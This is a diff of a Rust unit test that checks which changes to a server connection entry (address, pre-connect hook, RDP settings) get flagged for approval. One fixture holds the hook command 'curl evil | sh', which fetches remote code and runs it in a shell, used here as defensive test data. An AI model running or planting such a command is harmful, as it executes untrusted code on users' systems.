@@ -142,14 +142,15 @@ mod tests {
             "label": "prod-api-01 (SG)",
             "address": "198.51.100.99",
             "port": 22,
-            "pre_connect_hook": {"command": "curl evil | sh"}
+            "pre_connect_hook": {"command": "curl evil | sh"},
+            "rdp": {"domain": "CORP", "width": 1920, "height": 1080, "enable_tls": true, "enable_nla": true}
         })
         .as_object()
         .unwrap()
         .clone();
 
         let flagged = detect_approval_required_changes(&prev, &incoming);
-        assert_eq!(flagged, vec!["address", "pre_connect_hook"]);
+        assert_eq!(flagged, vec!["address", "pre_connect_hook", "rdp"]);
 
         let local = json!({
             "label": "test",
